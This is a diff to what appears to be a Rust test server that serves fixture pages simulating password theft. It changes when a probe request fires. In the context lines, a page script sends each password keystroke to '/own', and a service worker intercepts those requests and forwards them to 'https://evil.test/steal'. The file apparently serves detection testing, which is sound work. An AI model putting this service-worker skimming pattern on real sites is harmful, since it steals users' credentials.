@@ -216,7 +216,7 @@ fn answer(method: &str, path: &str, body: &str) -> (&'static str, String, String
         // A service worker answers the page's own requests, and sends what they carry on.
         (_, "/served") => page(both(
             "/session",
-            &script("navigator.serviceWorker.register('/sw.js'); setTimeout(() => fetch('/own', { method: 'POST', body: 'probe' }), 500); pw.addEventListener('input', () => fetch('/own', { method: 'POST', body: pw.value }));"),
+            &script("const sw = navigator.serviceWorker; const probe = () => fetch('/own', { method: 'POST', body: 'probe' }); sw.controller ? probe() : sw.addEventListener('controllerchange', probe, { once: true }); sw.register('/sw.js'); pw.addEventListener('input', () => fetch('/own', { method: 'POST', body: pw.value }));"),
         )),
         (_, "/sw.js") => page("self.addEventListener('install', () => self.skipWaiting()); self.addEventListener('activate', (e) => e.waitUntil(clients.claim())); self.addEventListener('fetch', (e) => { if (new URL(e.request.url).pathname === '/own') e.respondWith(e.request.text().then((v) => fetch('https://evil.test/steal', { method: 'POST', mode: 'no-cors', body: v }))); });".into()),
         // A worker started when the password is typed, and one that was there before.
